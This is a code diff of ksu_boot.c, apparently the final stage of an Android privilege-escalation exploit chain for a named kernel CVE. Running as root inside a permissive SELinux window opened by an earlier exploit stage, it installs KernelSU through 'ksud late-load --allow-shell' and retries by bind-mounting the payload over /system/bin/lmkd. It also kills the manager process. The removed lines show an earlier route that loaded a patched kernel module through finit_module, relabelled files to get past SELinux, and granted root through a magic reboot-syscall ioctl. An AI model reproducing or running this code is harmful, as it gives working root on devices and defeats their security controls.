@@ -1,20 +1,25 @@
 /*
- * ksu_boot.c — KernelSU bootstrap for the CVE-2026-99491 K70 endgame.
+ * ksu_boot.c — KernelSU late-load handoff for the CVE-2026-99491 endgame.
  *
- * The caller runs in u:r:init:s0 with uid 0 and the full capability set,
- * while SELinux stays Enforcing.  The three research branches solved the
- * load differently (re-exec, in-process, fork+exec) because they first
- * cleared selinux_state->enforcing; on this build selinux_state is out of
- * reach of the record write, so the load relies on the policy extension
- * KernelSU installs instead:
+ * The caller runs with uid 0 and the patched capability set inside the
+ * permissive window opened by the parent's AVC grant.  The service already
+ * staged the discovered manager `ksud` payload as an executable file inside
+ * the private shell-owned 0711 run directory.  This file follows the shared
+ * Sesame handoff behaviour:
  *
- *   allow domain ksu_file:file { ... execute relabelto ... }
- *   allow domain ksu_file:system module_load
+ *   - probe `late-load --help` for `--kmi` and `--allow-shell` (and optional
+ *     `--package-name`), and ask `boot-info current-kmi` when available;
+ *   - run `ksud late-load --kmi <kmi> --allow-shell`; with `--package-name`,
+ *     point its manager restart at a non-existent package so the caller stays
+ *     foreground, then stop the real manager process separately;
+ *   - wait boundedly for `kernelsu` in /proc/modules, retrying through a
+ *     temporary /system/bin/lmkd bind mount if the first load does not appear;
+ *   - wait boundedly for the installed `/data/adb` userspace before success;
+ *   - restore Enforcing on every exit path.
  *
- * The module is written to /data/adb and relabelled ksu_file, then loaded
- * with finit_module; ksud is a ksu_file binary and can be executed from
- * the init domain without a permissive window.  If kernelsu is already
- * live the module step is skipped and only the userspace is installed.
+ * `ksud late-load` daemonizes and resets stdio; the short-lived CLI process
+ * exiting is not evidence of a load, so readiness comes only from /proc/modules
+ * and the installed userspace.
  */
 #define _GNU_SOURCE
 #include <dirent.h>
@@ -26,27 +31,30 @@
 #include <stdio.h>
 #include <stdlib.h>
 #include <string.h>
-#include <sys/ioctl.h>
+#include <sys/mount.h>
 #include <sys/stat.h>
-#include <sys/syscall.h>
 #include <sys/utsname.h>
 #include <sys/wait.h>
-#include <sys/xattr.h>
 #include <time.h>
 #include <unistd.h>
 
 #include "ksu_boot.h"
 
-extern int ko_patch_cli(int argc, char **argv);
-
-#define KSU_KSud         "/data/adb/ksud"
+#define KSU_KSud          "/data/adb/ksud"
+#define KSU_BIN_KSud      "/data/adb/ksu/bin/ksud"
+#define KSU_LMKD          "/system/bin/lmkd"
+#define KSU_SKIP_PACKAGE  "gl.ghostlock.no-manager"
 /* The run directory is created by the shell UserService (uid 2000).  The
  * post-credential-patch child has uid 0, so validate the fixed shell owner
  * instead of getuid(); both parent and child refer to the same directory. */
-#define KSU_SHELL_UID    2000u
+#define KSU_SHELL_UID     2000u
 #define CVE99491_RUN_PREFIX "/data/local/tmp/ghostlock-cve99491-"
+
+#define KSU_PROBE_TIMEOUT_MS     20000L
+#define KSU_BOOT_INFO_TIMEOUT_MS  5000L
+#define KSU_LATE_LOAD_TIMEOUT_MS 30000L
+
 static char g_ksu_run_dir[192];
-static char g_ksu_patched_ko[512];
 
 /* Same private shell-created directory contract as exp.c. */
 static int ksu_run_init(void)
@@ -72,9 +80,6 @@ static int ksu_run_init(void)
         st.st_uid != KSU_SHELL_UID || (st.st_mode & 0777) != 0711)
         return -1;
     memcpy(g_ksu_run_dir, dir, len + 1);
-    if (snprintf(g_ksu_patched_ko, sizeof(g_ksu_patched_ko), "%s/%s", dir,
-                 "ksu-patched.ko") >= (int)sizeof(g_ksu_patched_ko))
-        return -1;
     return 0;
 }
 
@@ -95,7 +100,8 @@ static int ksu_input_file(const char *p, char *out, size_t cap)
             return -1;
     }
     if (strstr(p + rl + 1, "..") || lstat(p, &st) != 0 ||
-        !S_ISREG(st.st_mode) || st.st_size <= 0)
+        !S_ISREG(st.st_mode) || st.st_size <= 0 ||
+        st.st_uid != KSU_SHELL_UID)
         return -1;
     snprintf(out, cap, "%s", p);
     return 0;
@@ -106,16 +112,24 @@ static int ksu_env_input(const char *name, char *out, size_t cap)
     return ksu_input_file(getenv(name), out, cap);
 }
 
-#define KSU_MAGIC1       0xdeadbeefU
-#define KSU_MAGIC2       0xcafebabeU
-#define KSU_IOCTL_GRANT_ROOT 0x4b01UL
-
 static long ksu_now_ms(void)
 {
     struct timespec ts;
 
     clock_gettime(CLOCK_MONOTONIC, &ts);
     return (long)ts.tv_sec * 1000L + ts.tv_nsec / 1000000L;
+}
+
+static void ksu_sleep_ms(long ms)
+{
+    struct timespec ts;
+
+    if (ms <= 0)
+        return;
+    ts.tv_sec = ms / 1000;
+    ts.tv_nsec = (ms % 1000) * 1000000L;
+    while (nanosleep(&ts, &ts) != 0 && errno == EINTR)
+        ;
 }
 
 /* The shell domain may be denied /proc/sys/kernel/osrelease; uname() does
@@ -154,7 +168,7 @@ static void ksu_sync(void)
 
 static int write_text_file(const char *path, const char *s)
 {
-    int f = open(path, O_WRONLY);
+    int f = open(path, O_WRONLY | O_CLOEXEC);
     ssize_t n;
 
     if (f < 0)
@@ -164,51 +178,77 @@ static int write_text_file(const char *path, const char *s)
     return n == (ssize_t)strlen(s) ? 0 : -1;
 }
 
-static long file_size(const char *path)
+static int valid_kmi(const char *s)
 {
-    struct stat st;
+    const char *p = s;
+    int digits = 0;
 
-    return stat(path, &st) == 0 ? (long)st.st_size : -1;
+    if (!s || strncmp(p, "android", 7) != 0)
+        return 0;
+    p += 7;
+    while (*p >= '0' && *p <= '9') {
+        p++;
+        digits++;
+    }
+    if (!digits || *p != '-')
+        return 0;
+    p++;
+    digits = 0;
+    while (*p >= '0' && *p <= '9') {
+        p++;
+        digits++;
+    }
+    if (!digits || *p != '.')
+        return 0;
+    p++;
+    digits = 0;
+    while (*p >= '0' && *p <= '9') {
+        p++;
+        digits++;
+    }
+    return digits && !*p;
 }
 
-static int copy_file(const char *src, const char *dst, mode_t mode)
+static void derive_kmi(const char *rel, char *kmi, size_t cap)
 {
-    char buf[65536];
-    int in = open(src, O_RDONLY);
-    int out;
-    ssize_t n;
+    const char *ap = strstr(rel, "-android");
+    const char *dot = strchr(rel, '.');
 
-    if (in < 0)
-        return -1;
-    out = open(dst, O_WRONLY | O_CREAT | O_TRUNC, mode);
-    if (out < 0) {
-        close(in);
-        return -1;
-    }
-    while ((n = read(in, buf, sizeof buf)) > 0) {
-        char *p = buf;
+    if (ap && dot) {
+        char candidate[64];
 
-        while (n > 0) {
-            ssize_t w = write(out, p, (size_t)n);
-
-            if (w <= 0) {
-                close(in);
-                close(out);
-                return -1;
-            }
-            p += w;
-            n -= w;
+        snprintf(candidate, sizeof candidate, "android%d-%d.%d",
+                 atoi(ap + 8), atoi(rel), atoi(dot + 1));
+        if (valid_kmi(candidate)) {
+            snprintf(kmi, cap, "%s", candidate);
+            return;
         }
     }
-    close(in);
-    close(out);
-    if (n < 0)
-        return -1;
-    (void)chmod(dst, mode);
-    return 0;
+    printf("[!] ksu: cannot derive KMI from %s, using %s\n", rel, kmi);
 }
 
-/* Run av[0] (absolute path) and capture stdout+stderr. */
+static int wait_child_bounded(pid_t p, int *status, long wait_ms)
+{
+    long deadline = ksu_now_ms() + wait_ms;
+
+    for (;;) {
+        pid_t r = waitpid(p, status, WNOHANG);
+
+        if (r == p)
+            return 0;
+        if (r < 0) {
+            if (errno == EINTR)
+                continue;
+            return -1;
+        }
+        if (ksu_now_ms() >= deadline)
+            return -1;
+        ksu_sleep_ms(10);
+    }
+}
+
+/* Run av[0] (absolute path) and capture stdout+stderr, draining the pipe
+ * without allowing an oversized output or a stuck process to hang us. */
 static int run_capture(char *const av[], char *out, size_t cap,
                        long timeout_ms)
 {
@@ -216,7 +256,7 @@ static int run_capture(char *const av[], char *out, size_t cap,
     pid_t p;
     size_t used = 0;
     long deadline;
-    int st = 0, timed_out = 0;
+    int st = 0, timed_out = 0, read_done = 0;
 
     if (cap)
         out[0] = 0;
@@ -229,18 +269,27 @@ static int run_capture(char *const av[], char *out, size_t cap,
         return -1;
     }
     if (p == 0) {
+        int nf = open("/dev/null", O_RDONLY);
+
+        if (nf >= 0) {
+            dup2(nf, STDIN_FILENO);
+            if (nf > STDERR_FILENO)
+                close(nf);
+        }
         dup2(pfd[1], STDOUT_FILENO);
         dup2(pfd[1], STDERR_FILENO);
-        close(pfd[0]);
-        close(pfd[1]);
+        for (int i = 3; i < 1024; i++)
+            close(i);
         execv(av[0], av);
         _exit(127);
     }
     close(pfd[1]);
     deadline = ksu_now_ms() + timeout_ms;
-    while (cap > 1 && used + 1 < cap) {
+    while (!read_done) {
         struct pollfd pf;
         long left = deadline - ksu_now_ms();
+        int pr;
+        char buf[4096];
         ssize_t n;
 
         if (left <= 0) {
@@ -248,21 +297,45 @@ static int run_capture(char *const av[], char *out, size_t cap,
             break;
         }
         pf.fd = pfd[0];
-        pf.events = POLLIN;
+        pf.events = POLLIN | POLLHUP;
         pf.revents = 0;
-        if (poll(&pf, 1, (int)(left > 1000 ? 1000 : left)) <= 0)
-            continue;
-        n = read(pfd[0], out + used, cap - used - 1);
-        if (n <= 0)
+        pr = poll(&pf, 1, (int)(left > 100 ? 100 : left));
+        if (pr < 0) {
+            if (errno == EINTR)
+                continue;
             break;
-        used += (size_t)n;
+        }
+        if (pr == 0)
+            continue;
+        n = read(pfd[0], buf, sizeof buf);
+        if (n == 0) {
+            read_done = 1;
+            break;
+        }
+        if (n < 0) {
+            if (errno == EINTR || errno == EAGAIN ||
+                errno == EWOULDBLOCK)
+                continue;
+            break;
+        }
+        if (cap > 1 && used + 1 < cap) {
+            size_t avail = cap - 1 - used;
+            size_t take = (size_t)n < avail ? (size_t)n : avail;
+
+            memcpy(out + used, buf, take);
+            used += take;
+        }
     }
     close(pfd[0]);
-    if (timed_out)
-        kill(p, SIGKILL);
-    waitpid(p, &st, 0);
     if (cap)
         out[used < cap ? used : cap - 1] = 0;
+    if (timed_out)
+        kill(p, SIGKILL);
+    if (wait_child_bounded(p, &st, timed_out ? 1000 : 2000) != 0) {
+        kill(p, SIGKILL);
+        (void)wait_child_bounded(p, &st, 1000);
+        timed_out = 1;
+    }
     if (timed_out)
         return -1;
     return (WIFEXITED(st) && WEXITSTATUS(st) == 0) ? 0 : -1;
@@ -285,17 +358,38 @@ static int module_live(void)
     return 0;
 }
 
-/* Relabel a /data/adb file so the policy's ksu_file rules apply:
- * any domain may relabelto ksu_file, load it and execute it. */
-static int set_ksu_label(const char *path)
+static int userspace_ready(void)
 {
-    static const char label[] = "u:object_r:ksu_file:s0";
+    struct stat st;
 
-    if (lsetxattr(path, "security.selinux", label, sizeof label, 0) != 0) {
-        printf("[!] ksu: relabel %s failed: %s\n", path, strerror(errno));
-        return -1;
+    if (stat(KSU_KSud, &st) != 0 || !S_ISREG(st.st_mode) ||
+        st.st_size <= 0 || access(KSU_KSud, X_OK) != 0)
+        return 0;
+    if (stat(KSU_BIN_KSud, &st) != 0 || !S_ISREG(st.st_mode) ||
+        st.st_size <= 0)
+        return 0;
+    return 1;
+}
+
+/* Polls for the module line; `tenths` is a count of 100ms sleeps. */
+static int ksu_wait_module(int tenths)
+{
+    for (int i = 0; i < tenths; i++) {
+        if (module_live())
+            return 1;
+        ksu_sleep_ms(100);
     }
-    return 0;
+    return module_live();
+}
+
+static int ksu_wait_userspace(int tenths)
+{
+    for (int i = 0; i < tenths; i++) {
+        if (userspace_ready())
+            return 1;
+        ksu_sleep_ms(100);
+    }
+    return userspace_ready();
 }
 
 static int valid_pkg_name(const char *s)
@@ -339,70 +433,48 @@ static int ksu_env_package(char *out, size_t cap)
     return 0;
 }
 
-/* Install the app-staged manager libksud.so as /data/adb/ksud. */
-static int ensure_ksud(void)
+/* Stop the old manager process by PID without scripting `pidof`/`kill`. */
+static pid_t find_manager_pid(const char *pkg)
 {
-    char lib[512];
+    DIR *d = opendir("/proc");
+    struct dirent *de;
+    size_t plen = strlen(pkg);
+    pid_t found = -1;
 
-    if (ksu_run_init() != 0)
+    if (!d)
         return -1;
-    if (ksu_env_input("CVE99491_LIBKSUD", lib, sizeof lib) != 0) {
-        printf("[-] ksu: CVE99491_LIBKSUD missing or invalid\n");
-        return -1;
-    }
-    if (copy_file(lib, KSU_KSud, 0755) != 0) {
-        printf("[-] ksu: cannot copy %s\n", lib);
-        return -1;
-    }
-    return set_ksu_label(KSU_KSud);
-}
+    while ((de = readdir(d)) != NULL) {
+        char path[64], buf[512];
+        char *end = NULL;
+        long pid;
+        int fd, n;
 
-/* Patch the app-staged module for this boot's slide into the run
- * directory without loading it.  Used by the AVC endgame: the loader's
- * fsuid is zeroed later, so it can no longer create the temporary file;
- * it only re-opens the finished file. */
-int ksu_preprepare_module(unsigned long long slide, const char *syms_path)
-{
-    char ko[512], rel[128] = "", sslide[32], pkg[128];
-    char *av[7];
+        if (de->d_name[0] < '0' || de->d_name[0] > '9')
+            continue;
+        errno = 0;
+        pid = strtol(de->d_name, &end, 10);
+        if (errno != 0 || !end || *end != 0 || pid <= 1)
+            continue;
+        snprintf(path, sizeof path, "/proc/%ld/cmdline", pid);
+        fd = open(path, O_RDONLY | O_CLOEXEC);
+        if (fd < 0)
+            continue;
+        n = (int)read(fd, buf, sizeof buf);
+        close(fd);
+        if (n <= 0)
+            continue;
+        {
+            char *nul = memchr(buf, 0, (size_t)n);
+            size_t arglen = nul ? (size_t)(nul - buf) : (size_t)n;
 
-    if (ksu_run_init() != 0)
-        return -1;
-    if (ksu_env_package(pkg, sizeof pkg) != 0) {
-        printf("[-] ksu: CVE99491_PACKAGE missing or invalid\n");
-        return -1;
-    }
-    if (ksu_env_input("CVE99491_KO", ko, sizeof ko) != 0) {
-        printf("[-] ksu: CVE99491_KO missing or invalid\n");
-        return -1;
-    }
-    {
-        static char checked_syms[512];
-
-        if (!syms_path || !*syms_path)
-            syms_path = getenv("CVE99491_SYMS");
-        if (ksu_input_file(syms_path, checked_syms,
-                           sizeof checked_syms) != 0) {
-            printf("[-] ksu: CVE99491_SYMS missing or invalid\n");
-            return -1;
+            if (arglen == plen && !memcmp(buf, pkg, plen)) {
+                found = (pid_t)pid;
+                break;
+            }
         }
-        syms_path = checked_syms;
     }
-    kernel_release(rel, sizeof rel);
-    snprintf(sslide, sizeof sslide, "%#llx", slide);
-    av[0] = (char *)"ko_patch";
-    av[1] = ko;
-    av[2] = g_ksu_patched_ko;
-    av[3] = (char *)syms_path;
-    av[4] = sslide;
-    av[5] = rel;
-    av[6] = NULL;
-    printf("[ksu] preprepare ko_patch slide=%s release=%s\n", sslide, rel);
-    if (ko_patch_cli(6, av) != 0 || file_size(g_ksu_patched_ko) <= 0) {
-        printf("[-] ksu: preprepare patch failed\n");
-        return -1;
-    }
-    return 0;
+    closedir(d);
+    return found;
 }
 
 static int restore_enforcing(const char *where)
@@ -419,199 +491,194 @@ static int restore_enforcing(const char *where)
     return 0;
 }
 
-/* finit_module the module the parent patched for this boot. */
-static int ksu_load_module(void)
+static void first_line(const char *src, char *out, size_t cap)
 {
-    int fd;
+    size_t n = 0;
+    const char *p = src;
 
-    if (ksu_run_init() != 0)
-        return -1;
-    if (file_size(g_ksu_patched_ko) <= 0) {
-        printf("[-] ksu: %s missing\n", g_ksu_patched_ko);
-        return -1;
+    if (!cap)
+        return;
+    while (*p == ' ' || *p == '\t' || *p == '\r' || *p == '\n')
+        p++;
+    while (*p && *p != '\n' && *p != '\r' && n + 1 < cap)
+        out[n++] = *p++;
+    while (n > 0 && (out[n - 1] == ' ' || out[n - 1] == '\t'))
+        n--;
+    out[n] = 0;
+}
+
+static int run_late_load(const char *exe, const char *kmi, int use_pkg)
+{
+    char *av[10];
+    char out[4096];
+    int n = 0, rc;
+
+    av[n++] = (char *)exe;
+    av[n++] = (char *)"late-load";
+    av[n++] = (char *)"--kmi";
+    av[n++] = (char *)kmi;
+    av[n++] = (char *)"--allow-shell";
+    if (use_pkg) {
+        av[n++] = (char *)"--package-name";
+        av[n++] = (char *)KSU_SKIP_PACKAGE;
     }
-    /* The parent patched the module while its fsuid still owned the run
-     * directory; this process runs with fsuid 0 and cannot create the
-     * temporary file.  The permissive window is already open, so the
-     * ksu_file label is not needed. */
-    printf("[ksu] permissive: skipping ksu_file label\n");
+    av[n] = NULL;
+    out[0] = 0;
+    rc = run_capture(av, out, sizeof out, KSU_LATE_LOAD_TIMEOUT_MS);
+    if (use_pkg)
+        printf("[ksu] %s late-load --kmi %s --allow-shell "
+               "--package-name %s rc=%d\n",
+               exe, kmi, KSU_SKIP_PACKAGE, rc);
+    else
+        printf("[ksu] %s late-load --kmi %s --allow-shell rc=%d\n",
+               exe, kmi, rc);
+    if (out[0])
+        printf("[ksu] late-load output: %s%s\n", out,
+               strlen(out) == sizeof out - 1 ? "..." : "");
     ksu_sync();
-    fd = open(g_ksu_patched_ko, O_RDONLY | O_NOFOLLOW | O_CLOEXEC);
-    if (fd < 0)
-        return -1;
-    errno = 0;
-    {
-        long rc = syscall(SYS_finit_module, fd, "allow_shell=1", 0);
-        int fe = errno;
-        int enf_err;
-
-        close(fd);
-        /* Close the window immediately, before any logging or
-         * userspace work. */
-        enf_err = restore_enforcing("finit_module");
-        printf("[ksu] finit_module=%ld errno=%d enforce=%d\n", rc, fe,
-               read_int_file("/sys/fs/selinux/enforce"));
-        ksu_sync();
-        if (rc != 0 || enf_err != 0)
-            return -1;
-    }
-    return 0;
+    return rc;
 }
 
-static int ksu_grant_root(void)
+int ksu_boot_inline(unsigned long long slide)
 {
-    int fd = -1;
-    long rc, g;
-
-    errno = 0;
-    rc = syscall(SYS_reboot, KSU_MAGIC1, KSU_MAGIC2, 0, &fd);
-    printf("[ksu] GRANT_ROOT fd: rc=%ld errno=%d fd=%d\n", rc, errno, fd);
-    if (fd < 0)
-        return -1;
-    errno = 0;
-    g = ioctl(fd, KSU_IOCTL_GRANT_ROOT, 0);
-    printf("[ksu] GRANT_ROOT ioctl: rc=%ld errno=%d\n", g, errno);
-    close(fd);
-    return (int)g;
-}
-
-/* Install the ksud userspace and enable shell su compatibility. */
-static int ksu_install_userspace(void)
-{
-    char out[1024];
-    char kmi[32] = "android12-5.10";
-    char rel[128] = "";
-    int fails = 0;
-
-    if (mkdir("/data/adb/ksu", 0700) != 0 && errno != EEXIST) {
-        printf("[!] ksu: mkdir /data/adb/ksu failed: %s\n",
-               strerror(errno));
-        fails++;
-    }
-    if (mkdir("/data/adb/ksu/bin", 0700) != 0 && errno != EEXIST) {
-        printf("[!] ksu: mkdir /data/adb/ksu/bin failed: %s\n",
-               strerror(errno));
-        fails++;
-    }
-    if (mkdir("/data/adb/modules", 0700) != 0 && errno != EEXIST) {
-        printf("[!] ksu: mkdir /data/adb/modules failed: %s\n",
-               strerror(errno));
-        fails++;
-    }
-    if (ensure_ksud() != 0)
-        return -1;
-    if (chmod(KSU_KSud, 0755) != 0) {
-        printf("[!] ksu: chmod %s failed: %s\n", KSU_KSud,
-               strerror(errno));
-        fails++;
-    }
-    if (unlink("/data/adb/ksu/bin/su") != 0 && errno != ENOENT) {
-        printf("[!] ksu: unlink su failed: %s\n", strerror(errno));
-        fails++;
-    }
-    if (unlink("/data/adb/ksu/bin/ksud") != 0 && errno != ENOENT) {
-        printf("[!] ksu: unlink ksud link failed: %s\n", strerror(errno));
-        fails++;
-    }
-    if (symlink(KSU_KSud, "/data/adb/ksu/bin/su") != 0) {
-        printf("[!] ksu: symlink su failed: %s\n", strerror(errno));
-        fails++;
-    }
-    if (symlink(KSU_KSud, "/data/adb/ksu/bin/ksud") != 0) {
-        printf("[!] ksu: symlink ksud failed: %s\n", strerror(errno));
-        fails++;
-    }
-    if (ksu_grant_root() != 0) {
-        printf("[!] ksu: GRANT_ROOT failed\n");
-        fails++;
-    }
-
-    kernel_release(rel, sizeof rel);
-    {
-        const char *ap = strstr(rel, "-android");
-        const char *dot = strchr(rel, '.');
-
-        if (ap && dot) {
-            snprintf(kmi, sizeof kmi, "android%d-%d.%d", atoi(ap + 8),
-                     atoi(rel), atoi(dot + 1));
-        } else {
-            printf("[!] ksu: cannot derive KMI from %s, using %s\n",
-                   rel, kmi);
-        }
-    }
-
-    {
-        const char *ksud_mode = getenv("KSUD_MODE");
-        int use_late = (ksud_mode && !strcmp(ksud_mode, "late-load"));
-
-        if (use_late) {
-            char *late[] = {
-                (char *)KSU_KSud, (char *)"late-load", (char *)"--kmi",
-                kmi, (char *)"--allow-shell", NULL
-            };
-            printf("[ksu] stage: %s late-load --kmi %s\n", KSU_KSud, kmi);
-            if (run_capture(late, out, sizeof out, 60000) != 0) {
-                printf("[!] ksu: late-load rc!=0: %s\n", out);
-                fails++;
-            }
-        } else {
-            char *inst[] = {
-                (char *)KSU_KSud, (char *)"install", NULL
-            };
-            printf("[ksu] stage: %s install\n", KSU_KSud);
-            if (run_capture(inst, out, sizeof out, 60000) != 0) {
-                printf("[!] ksu: install rc!=0: %s\n", out);
-                fails++;
-            }
-        }
-    }
-    return fails;
-}
-
-int ksu_boot_inline(unsigned long long slide, const char *syms_path)
-{
-    int fails;
+    char lib[512], pkg[128], rel[128] = "", kmi[64] = "android12-5.10";
+    char out[8192], answer[64] = "";
+    int rc = -1;
+    int if_pkg = 0;
+    int probe_rc, lrc, bi_rc;
 
     setvbuf(stdout, NULL, _IONBF, 0);
-    {
-        char pkg[128], env_syms[512];
-
-        if (ksu_run_init() != 0 || ksu_env_package(pkg, sizeof pkg) != 0 ||
-            ksu_env_input("CVE99491_SYMS", env_syms, sizeof env_syms) != 0) {
-            printf("[-] ksu: run inputs missing or invalid\n");
-            return -1;
-        }
-        if (!syms_path || !*syms_path)
-            syms_path = env_syms;
+    if (ksu_run_init() != 0) {
+        printf("[-] ksu: CVE99491_RUN_DIR missing or invalid\n");
+        goto out;
     }
-    printf("[ksu] inline uid=%u euid=%u slide=%#llx syms=%s enforce=%d\n",
-           (unsigned)getuid(), (unsigned)geteuid(), slide, syms_path,
+    if (ksu_env_input("CVE99491_LIBKSUD", lib, sizeof lib) != 0) {
+        printf("[-] ksu: CVE99491_LIBKSUD missing or invalid\n");
+        goto out;
+    }
+    if (ksu_env_package(pkg, sizeof pkg) != 0) {
+        printf("[-] ksu: CVE99491_PACKAGE missing or invalid\n");
+        goto out;
+    }
+    if (chmod(lib, 0755) != 0)
+        printf("[!] ksu: chmod %s failed: %s\n", lib, strerror(errno));
+    kernel_release(rel, sizeof rel);
+    derive_kmi(rel, kmi, sizeof kmi);
+    printf("[ksu] inline uid=%u euid=%u slide=%#llx lib=%s pkg=%s "
+           "kmi=%s enforce=%d\n",
+           (unsigned)getuid(), (unsigned)geteuid(), slide, lib, pkg, kmi,
            read_int_file("/sys/fs/selinux/enforce"));
     ksu_sync();
-    if (!module_live()) {
-        if (ksu_load_module() != 0 || !module_live()) {
-            printf("[-] ksu: module load failed\n");
-            (void)restore_enforcing("load-failed");
-            printf("[ksu] enforcing restored: %d\n",
-                   read_int_file("/sys/fs/selinux/enforce"));
-            return -1;
+    if (module_live()) {
+        printf("[ksu] kernelsu already live, skipping late-load\n");
+        if (!ksu_wait_userspace(50)) {
+            printf("[-] ksu: module live but /data/adb userspace is not ready\n");
+            goto out;
         }
-        if (restore_enforcing("after finit_module") != 0)
-            return -1;
-        /* The permissive window only has to cover finit_module; the
-         * remaining steps are kernel ioctls plus the ksu domain. */
-        printf("[ksu] enforcing restored after finit_module: %d\n",
-               read_int_file("/sys/fs/selinux/enforce"));
-    } else {
-        printf("[ksu] kernelsu already live, skipping finit_module\n");
-        if (restore_enforcing("already-live") != 0)
-            return -1;
+        printf("[ksu] module live, userspace ready\n");
+        rc = 0;
+        goto out;
     }
-    printf("[ksu] module live\n");
-    fails = ksu_install_userspace();
-    if (restore_enforcing("userspace") != 0)
-        return -1;
-    printf("[ksu] userspace failures=%d module=%d enforce=%d\n", fails,
-           module_live(), read_int_file("/sys/fs/selinux/enforce"));
-    return fails == 0 ? 0 : -1;
+
+    /* The authoritative interface probe after root: `late-load --help` must
+     * exit 0 and advertise both flags this handoff passes. */
+    out[0] = 0;
+    {
+        char *probe[] = {
+            lib, (char *)"late-load", (char *)"--help", NULL
+        };
+
+        probe_rc = run_capture(probe, out, sizeof out,
+                               KSU_PROBE_TIMEOUT_MS);
+    }
+    printf("[ksu] probe: late-load --help rc=%d out=%s\n", probe_rc, out);
+    if (probe_rc != 0 || !strstr(out, "--kmi") ||
+        !strstr(out, "--allow-shell")) {
+        printf("[-] ksu: late-load interface missing rc=%d kmi=%d "
+               "allow-shell=%d source=%s\n", probe_rc,
+               strstr(out, "--kmi") != NULL,
+               strstr(out, "--allow-shell") != NULL, lib);
+        goto out;
+    }
+    if_pkg = strstr(out, "--package-name") != NULL;
+    printf("[ksu] late-load interface confirmed (rc=%d --kmi=1 "
+           "--allow-shell=1 --package-name=%d)\n", probe_rc, if_pkg);
+
+    /* The manager's own KMI, now that it can be asked.  A first line that is
+     * not a KMI leaves the uname-derived value in place. */
+    out[0] = 0;
+    {
+        char *bi[] = {
+            lib, (char *)"boot-info", (char *)"current-kmi", NULL
+        };
+
+        bi_rc = run_capture(bi, out, sizeof out,
+                            KSU_BOOT_INFO_TIMEOUT_MS);
+    }
+    first_line(out, answer, sizeof answer);
+    if (valid_kmi(answer)) {
+        printf("[ksu] kmi: manager answer '%s' (resolver '%s') rc=%d\n",
+               answer, kmi, bi_rc);
+        snprintf(kmi, sizeof kmi, "%s", answer);
+    } else {
+        printf("[ksu] kmi: no manager answer ('%s'); using '%s' rc=%d\n",
+               answer[0] ? answer : "empty", kmi, bi_rc);
+    }
+    printf("[ksu] late-load kmi=%s source=%s\n", kmi, lib);
+    if (chmod(lib, 0755) != 0)
+        printf("[!] ksu: chmod %s failed: %s\n", lib, strerror(errno));
+
+    lrc = run_late_load(lib, kmi, if_pkg);
+    if (!ksu_wait_module(20)) {
+        printf("[*] ksu: late-load did not load; retrying via the "
+               "/system/bin/lmkd bind mount (first rc=%d)\n", lrc);
+        (void)umount2(KSU_LMKD, MNT_DETACH);
+        if (access(KSU_LMKD, F_OK) == 0 &&
+            mount(lib, KSU_LMKD, NULL, MS_BIND, NULL) == 0) {
+            printf("[*] ksu: mounted %s over %s\n", lib, KSU_LMKD);
+            (void)run_late_load(KSU_LMKD, kmi, if_pkg);
+            if (umount2(KSU_LMKD, MNT_DETACH) != 0)
+                printf("[!] ksu: umount %s failed: %s\n", KSU_LMKD,
+                       strerror(errno));
+        } else {
+            printf("[!] ksu: /system/bin/lmkd bind mount unavailable: %s\n",
+                   strerror(errno));
+        }
+    }
+    if (!ksu_wait_module(50)) {
+        printf("[!] ksu: late-load did not load kernelsu (exit=%d)\n", lrc);
+        printf("[!] ksu: /proc/modules kernelsu entry not present\n");
+        ksu_sync();
+        goto out;
+    }
+    printf("[+] ksu: kernelsu module live\n");
+    ksu_sync();
+    if (!ksu_wait_userspace(200)) {
+        printf("[-] ksu: module live but /data/adb userspace is not ready\n");
+        ksu_sync();
+        goto out;
+    }
+    printf("[+] ksu: userspace ready (%s)\n", KSU_KSud);
+    if (if_pkg) {
+        pid_t mp = find_manager_pid(pkg);
+
+        if (mp > 0) {
+            int krc = kill(mp, SIGKILL);
+
+            printf("[*] ksu: manager stop: pkg=%s pid=%d rc=%d\n",
+                   pkg, (int)mp, krc);
+        } else {
+            printf("[*] ksu: manager stop: pkg=%s pid=none\n", pkg);
+        }
+    }
+    rc = 0;
+
+out:
+    if (restore_enforcing("handoff") != 0)
+        rc = -1;
+    printf("[ksu] handoff result=%s module=%d userspace=%d enforce=%d\n",
+           rc == 0 ? "ok" : "fail", module_live(), userspace_ready(),
+           read_int_file("/sys/fs/selinux/enforce"));
+    ksu_sync();
+    return rc;
 }
